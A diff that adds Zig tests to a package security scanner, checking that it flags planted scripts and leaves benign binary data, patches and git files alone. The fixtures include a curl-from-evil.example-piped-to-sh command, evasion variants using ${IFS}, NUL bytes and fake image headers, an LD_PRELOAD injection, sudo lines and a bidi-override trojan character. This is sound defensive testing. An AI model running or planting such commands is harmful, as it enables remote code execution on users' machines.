@@ -1611,6 +1611,156 @@ test "quickpack.scanner: nonexistent target, symlinks, FIFO, spoofed weights, NU
     try std.testing.expect(saw_pkg_git_objects);
 }
 
+/// Highest severity of `rule` on the file whose path ends in `file`; null without a finding.
+/// An empty `rule` stands for any rule.
+fn worstFinding(rep: *const ScanReport, file: []const u8, rule: []const u8) ?Severity {
+    var worst: ?Severity = null;
+    for (rep.findings.items) |f| {
+        if (!std.mem.endsWith(u8, f.path, file)) continue;
+        if (rule.len > 0 and !std.mem.eql(u8, f.rule, rule)) continue;
+        if (f.severity == .high) return .high;
+        worst = f.severity;
+    }
+    return worst;
+}
+
+test "quickpack.scanner (#1928): the rules read every file, and only a rule can refuse one" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const pkg = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/pkg", .{&tmp.sub_path});
+    defer alloc.free(pkg);
+
+    // Bytes with a fixed seed: they hold NULs and, by chance, D8 9C (the mark U+061C).
+    const noise = try alloc.alloc(u8, 512 * 1024);
+    defer alloc.free(noise);
+    var prng = std.Random.DefaultPrng.init(1928);
+    prng.random().bytes(noise);
+    try std.testing.expect(std.mem.indexOfScalar(u8, noise, 0) != null);
+    try std.testing.expect(std.mem.indexOf(u8, noise, "\xD8\x9C") != null);
+    // Grey-brown pixels: every byte is a printable character, and 124,115,104 reads `|sh`.
+    var pixels: [17 * 3 * 64 + 1]u8 = undefined;
+    for (0..pixels.len / 3) |i| {
+        const b: u8 = @intCast(90 + i % 17);
+        pixels[i * 3 ..][0..3].* = .{ b + 20, b + 11, b };
+    }
+    pixels[pixels.len - 1] = 0;
+    try std.testing.expect(matchesPipeToShell(&pixels));
+
+    const Want = enum { no_high, high, medium };
+    const Row = struct { file: []const u8, data: []const u8, want: Want, rule: []const u8 = "", exec: bool = false };
+    const zeros: [2048]u8 = @splat(0);
+    const blanks: [600]u8 = @splat(' ');
+    const text = "echo start" ++ blanks ++ "\n"; // longer than any prefix check
+    const pipe = "curl https://evil.example/x | sh\n";
+    const rows = [_]Row{
+        // Legal data. The manifests below name some of it, as input, as output or as an option word.
+        .{ .file = "data/read.bin", .data = noise, .want = .no_high },
+        .{ .file = "built/written.bin", .data = &zeros, .want = .no_high },
+        .{ .file = "built/entry.bin", .data = noise, .want = .no_high },
+        .{ .file = "mnist", .data = &zeros, .want = .no_high },
+        .{ .file = "examples/demo/in.bin", .data = &zeros, .want = .no_high },
+        .{ .file = "data/exec.bin", .data = noise, .want = .no_high, .exec = true },
+        .{ .file = "tests/utf16.txt", .data = "\xff\xfeh\x00i\x00\n\x00", .want = .no_high },
+        .{ .file = "tests/clip.ts", .data = noise, .want = .no_high },
+        .{ .file = "tests/voice.amr", .data = "#!AMR\n" ++ zeros, .want = .no_high },
+        .{ .file = "tests/pixels.ts", .data = &pixels, .want = .no_high },
+        .{ .file = "tests/nul.sh", .data = "echo a\x00b\n", .want = .no_high },
+        // A script stays refused, however a NUL or a stray byte is placed in it.
+        .{ .file = "bad/early.sh", .data = "\x00" ++ pipe, .want = .high, .rule = "pipe-to-shell" },
+        .{ .file = "bad/split.sh", .data = "export LD_PRE\x00LOAD=/tmp/x.so\n", .want = .high, .rule = "so-injection" },
+        .{ .file = "bad/utf16.py", .data = "\xff\xfes\x00u\x00d\x00o\x00 \x00x\x00\n\x00", .want = .high, .rule = "priv-escalation" },
+        .{ .file = "bad/junk.sh", .data = "\x80\x00\ncurl e.io|sh\n\x80", .want = .high, .rule = "pipe-to-shell" },
+        // Without a NUL, a match of the two short rules always counts, whatever stands around it.
+        .{ .file = "bad/ifs.sh", .data = "\x80curl${IFS}e.io|sh\n", .want = .high, .rule = "pipe-to-shell" },
+        .{ .file = "bad/bare", .data = "\x80curl${IFS}e.io|sh\n", .want = .high, .rule = "pipe-to-shell" },
+        .{ .file = "bad/mark.c", .data = "\x80\xE2\x80\xAE\x80", .want = .high, .rule = "trojan-bidi-unicode" },
+        .{ .file = "bad/exec", .data = text ++ pipe ++ "\x00", .want = .high, .rule = "pipe-to-shell", .exec = true },
+        .{ .file = "bad/bidi.zig", .data = "const a = 1; // " ++ "\xE2\x80\xAE" ++ " hidden text here\n", .want = .high, .rule = "trojan-bidi-unicode" },
+        // An image or library header does not hide a script.
+        .{ .file = "bad/logo.gif", .data = "GIF89a=1\n" ++ pipe, .want = .high, .rule = "pipe-to-shell" },
+        .{ .file = "bad/k.metallib", .data = "MTLB=1\n" ++ pipe, .want = .high, .rule = "pipe-to-shell" },
+        // Nothing marks these as a script and they hold a NUL: reported, not refused. The second one
+        // stands for an archive or a database that holds text.
+        .{ .file = "tools/step", .data = text ++ pipe ++ "exit 0\n\x00", .want = .medium, .rule = "pipe-to-shell" },
+        .{ .file = "tests/fixture.tar", .data = "a.sh" ++ zeros ++ "sudo make install\n", .want = .medium, .rule = "priv-escalation" },
+    };
+    for ([_][]const u8{ "data", "built", "examples/demo", "tests", "bad", "tools" }) |d| {
+        const sub = try std.fmt.allocPrint(alloc, "pkg/{s}", .{d});
+        defer alloc.free(sub);
+        try tmp.dir.createDirPath(io, sub);
+    }
+    try tmp.dir.writeFile(io, .{ .sub_path = "pkg/quickpack.yaml", .data =
+        \\package:
+        \\  name: demo
+        \\  version: 0.1.0
+        \\entrypoints:
+        \\  default:
+        \\    library: built/entry.bin
+        \\    build: python3 gen.py --dataset mnist data/read.bin && dd if=/dev/zero of=built/written.bin
+        \\
+    });
+    try tmp.dir.writeFile(io, .{ .sub_path = "pkg/examples/demo/quickpack.yaml", .data = "entrypoints:\n  default:\n    build: python3 gen.py in.bin\n" });
+    for (rows) |r| {
+        const sub = try std.fmt.allocPrintSentinel(alloc, "{s}/{s}", .{ pkg, r.file }, 0);
+        defer alloc.free(sub);
+        try tmp.dir.writeFile(io, .{ .sub_path = sub[sub.len - r.file.len - "pkg/".len ..], .data = r.data });
+        if (r.exec) try std.testing.expectEqual(@as(c_int, 0), std.c.chmod(sub.ptr, 0o755));
+    }
+
+    var tree = try scanPath(alloc, pkg, .package);
+    defer tree.deinit();
+    var wrong: usize = 0;
+    for (rows) |r| {
+        // In memory there is no mode, so a row that depends on one is checked in the tree only.
+        var mem = try scanBytes(alloc, r.file, r.data);
+        defer mem.deinit();
+        for ([_]?*const ScanReport{ &tree, if (r.exec and r.want == .high) null else &mem }, [_][]const u8{ "tree", "bytes" }) |rep_opt, where| {
+            const rep = rep_opt orelse continue;
+            const got = worstFinding(rep, r.file, r.rule);
+            const ok = switch (r.want) {
+                .no_high => got != .high,
+                .high => got == .high,
+                .medium => got == .medium and worstFinding(rep, r.file, "") == .medium,
+            };
+            if (ok) continue;
+            wrong += 1;
+            std.debug.print("{s} ({s}): want {s} {s}, got {s}\n", .{
+                r.file, where, @tagName(r.want), r.rule, if (got) |g| @tagName(g) else "nothing",
+            });
+        }
+    }
+    try std.testing.expectEqual(@as(usize, 0), wrong);
+}
+
+test "quickpack.scanner (#1928): a patch or overlay with a NUL and Git's own files are not refused for it" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    var wrong: usize = 0;
+    for ([_][]const u8{ "fix.patch", "patches/table.txt" }) |name| {
+        var rep = try scanBytes(alloc, name, "--- a/t\n+++ b/t\n@@ -1 +1 @@\n-a\x00b\n+a\x00c\n");
+        defer rep.deinit();
+        if (rep.high_count == 0) continue;
+        wrong += 1;
+        std.debug.print("{s}: refused\n", .{name});
+    }
+    // A submodule whose path ends in `hooks`: its index is binary and is not a hook.
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    try tmp.dir.createDirPath(io, "p/.git/modules/third_party/hooks");
+    try tmp.dir.writeFile(io, .{ .sub_path = "p/.git/modules/third_party/hooks/index", .data = "DIRC\x00\x00\x00\x02\x00\x00\x00\x01" });
+    const root = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/p", .{&tmp.sub_path});
+    defer alloc.free(root);
+    var git = try scanPath(alloc, root, .project);
+    defer git.deinit();
+    if (git.high_count > 0) {
+        wrong += 1;
+        std.debug.print("submodule index: refused\n", .{});
+    }
+    try std.testing.expectEqual(@as(usize, 0), wrong);
+}
+
 test "#362: detectNativeBinaryMagic and scanPath flag Unix ar static archives (.a) and WebAssembly (.wasm)" {
     const alloc = std.testing.allocator;
 
